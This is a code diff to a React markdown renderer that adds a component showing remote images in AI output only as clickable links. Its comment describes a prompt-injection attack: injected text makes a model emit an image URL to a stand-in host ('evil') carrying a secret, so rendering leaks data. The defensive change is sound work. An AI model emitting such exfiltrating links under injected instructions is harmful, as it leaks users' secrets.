@@ -121,7 +121,32 @@ function CodeBlock({
 // Markdown component overrides
 // ---------------------------------------------------------------------------
 
+/**
+ * AI output never loads remote images. A document with an injected prompt
+ * could make the model emit `![](https://evil/?d=<secret>)`, and rendering it
+ * would leak data with no click. Show a link the user can choose to open.
+ */
+export const BlockedImage: NonNullable<Components["img"]> = ({ src, alt }) => {
+  const label = alt?.trim() || "image";
+  if (typeof src !== "string" || !/^https?:\/\//i.test(src)) {
+    return <span className="text-muted-foreground">[{label}]</span>;
+  }
+  return (
+    <a
+      href={src}
+      target="_blank"
+      rel="noopener noreferrer nofollow"
+      referrerPolicy="no-referrer"
+      title={src}
+      className="text-muted-foreground underline underline-offset-2"
+    >
+      [{label}]
+    </a>
+  );
+};
+
 export const markdownComponents: Components = {
+  img: BlockedImage,
   h1: ({ children }) => (
     <h1 className="mb-3 mt-4 text-lg font-bold">{children}</h1>
   ),
